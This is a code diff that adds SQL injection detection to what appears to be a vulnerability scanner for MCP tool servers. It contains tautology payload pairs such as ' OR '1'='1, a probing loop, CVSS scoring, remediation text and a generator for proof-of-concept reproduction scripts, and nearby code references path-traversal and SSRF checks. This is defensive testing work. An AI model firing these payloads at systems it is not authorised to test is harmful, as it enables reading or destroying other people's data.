@@ -49,6 +49,21 @@ def _cmd_payloads(base: str) -> list[str]:
     return [base + s for s in _CMD_SUFFIXES]
 
 
+# SQL injection via a boolean differential. A vulnerable tool concatenates an identifier/value
+# argument straight into a query, so a tautology-TRUE payload dumps rows that a specific id never
+# would, while the tautology-FALSE twin returns nothing. A parameterised-safe tool, and a tool
+# that merely searches for the literal string, leave BOTH empty -- which is what keeps "run this
+# SQL" tools (where injecting SQL is the intended function, not a flaw) and plain search off this.
+def _sqli_pairs(base: str) -> list[tuple[str, str]]:
+    """(_true, _false) payload twins across quote styles; same `base` so only the tautology differs."""
+    return [
+        (f"{base}' OR '1'='1", f"{base}' OR '1'='2"),
+        (f"{base}' OR '1'='1' -- ", f"{base}' OR '1'='2' -- "),
+        (f'{base}" OR "1"="1', f'{base}" OR "1"="2'),
+        (f"{base} OR 1=1", f"{base} OR 1=2"),  # unquoted / numeric context
+    ]
+
+
 def _looks_stringy(schema: dict[str, Any]) -> bool:
     t = schema.get("type")
     return t == "string" or (isinstance(t, list) and "string" in t) or t is None
@@ -174,6 +189,24 @@ async def probe_tools(
                                              proof="listener received the request", arguments=args))
                         break
 
+                # --- SQL injection: proof is a tautology-TRUE dumping data its FALSE twin does not ---
+                sqli_base = f"zzz{secrets.token_hex(6)}"  # an id that cannot match a real row
+                for p_true, p_false in _sqli_pairs(sqli_base):
+                    r_true, e_true = await _call_result(client, tool.name, place(p_true), timeout)
+                    r_false, e_false = await _call_result(client, tool.name, place(p_false), timeout)
+                    if e_true or e_false:
+                        continue
+                    n_true = _norm_response(r_true, p_true, p_false, sentinel=sqli_base)
+                    n_false = _norm_response(r_false, p_true, p_false, sentinel=sqli_base)
+                    false_empty = (not n_false) or bool(_REJECTION.search(n_false))
+                    true_data = bool(n_true) and not _REJECTION.search(n_true)
+                    if true_data and false_empty and n_true != n_false:
+                        findings.append(dict(kind="sql_injection", tool=tool.name, param=param,
+                                             payload=p_true, payload_false=p_false,
+                                             proof=f"tautology-TRUE returned data a FALSE twin did not: {n_true[:120]!r}",
+                                             arguments=place(p_true)))
+                        break
+
                 if on_attempt:
                     await on_attempt({"tool": tool.name, "param": param})
 
@@ -293,8 +326,12 @@ _CVSS = {
     "ssrf": dict(attack_vector="N", attack_complexity="L", privileges_required="N",
                  user_interaction="N", scope="C", confidentiality="H",
                  integrity="L", availability="N"),
+    "sql_injection": dict(attack_vector="N", attack_complexity="L", privileges_required="N",
+                          user_interaction="N", scope="U", confidentiality="H",
+                          integrity="H", availability="L"),
 }
-_SEVERITY = {"command_injection": "critical", "path_traversal": "high", "ssrf": "high"}
+_SEVERITY = {"command_injection": "critical", "path_traversal": "high", "ssrf": "high",
+             "sql_injection": "critical"}
 
 _TEXT = {
     "command_injection": dict(
@@ -321,6 +358,19 @@ _TEXT = {
         remediation=("1. Resolve the final path and verify it stays within the intended root "
                      "(`realpath` + prefix check) before opening it.\n2. Reject `..`, absolute paths "
                      "and symlinks that escape the root.\n3. Serve by id from an allowlist, not by raw path."),
+    ),
+    "sql_injection": dict(
+        title="SQL injection in `{tool}` (`{param}`)",
+        description=("Tool `{tool}` concatenates its `{param}` argument into a SQL query instead of "
+                     "binding it as a parameter, so argument text alters the query. Confirmed by a "
+                     "boolean differential: a tautology-TRUE value returned rows that its otherwise "
+                     "identical tautology-FALSE twin did not. (OWASP A03; CWE-89)"),
+        impact=("Anyone who can call this tool reads, alters or destroys arbitrary rows in the "
+                "database -- not just the rows the tool was meant to expose -- and may escalate to "
+                "file or command access depending on the engine. An AI agent can be steered into it."),
+        remediation=("1. Use parameterised queries / bound placeholders; never build SQL by string "
+                     "concatenation.\n2. If an identifier (table/column) must be dynamic, map it "
+                     "through a strict allowlist.\n3. Apply least-privilege DB credentials."),
     ),
     "ssrf": dict(
         title="Server-side request forgery in `{tool}` (`{param}`)",
@@ -367,6 +417,21 @@ def _poc_script(target: Any, finding: dict[str, Any]) -> str:
             '    import time; time.sleep(0.2); httpd.shutdown()\n'
             '    assert any(nonce in p for p in seen), "NOT reproduced: no request reached the listener"\n'
             f'    print("REPRODUCED: SSRF in {tool} -- server fetched our internal URL")\n\n\n'
+            'asyncio.run(main())\n')
+    if kind == "sql_injection":
+        return head + (
+            f'    true_p = {finding["payload"]!r}; false_p = {finding["payload_false"]!r}\n'
+            '    def swap(v, a, b):  # recorded TRUE payload -> the FALSE twin, wherever it sits\n'
+            '        if isinstance(v, str): return b if v == a else v\n'
+            '        if isinstance(v, list): return [swap(x, a, b) for x in v]\n'
+            '        return v\n'
+            '    false_args = {k: swap(v, true_p, false_p) for k, v in ARGS.items()}\n'
+            '    def text(r): return "\\n".join(b.text for b in r.content if getattr(b, "text", None))\n'
+            '    async with mcp.Client(TARGET) as client:\n'
+            f'        t = text(await client.call_tool({tool!r}, ARGS))\n'
+            f'        fr = text(await client.call_tool({tool!r}, false_args))\n'
+            '    assert t.strip() and t != fr, f"NOT reproduced: TRUE/FALSE did not diverge ({t[:120]!r} vs {fr[:120]!r})"\n'
+            f'    print("REPRODUCED: SQL injection in {tool} -- tautology-TRUE dumped data its FALSE twin did not")\n\n\n'
             'asyncio.run(main())\n')
     proof = finding["proof"]
     check = ('re.search(r"root:[^\\n:]*:0:[0-9]+:", observed)' if kind == "path_traversal"
